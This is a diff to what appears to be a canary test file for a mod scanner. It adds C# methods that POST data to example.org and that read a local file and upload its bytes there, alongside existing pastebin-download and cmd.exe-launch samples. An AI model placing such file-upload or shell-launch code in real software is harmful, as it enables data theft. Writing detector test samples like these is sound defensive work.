@@ -29,6 +29,12 @@ namespace ModScanCanary
         // network + suspicious-host
         static void Download() => new WebClient().DownloadData("https://pastebin.com/raw/canary");
 
+        // network-upload: a request body sent with a type the mod already uses for downloads
+        static void Post() => new HttpClient().PostAsync("https://example.org/canary", new StringContent("canary"));
+
+        // file-upload: a local file read and sent from one method
+        static void SendFile(string path) => new WebClient().UploadData("https://example.org/canary", System.IO.File.ReadAllBytes(path));
+
         // process, escalated to alert by the shell string in the same method
         static void Shell() => Process.Start("cmd.exe", "/c echo canary");
 
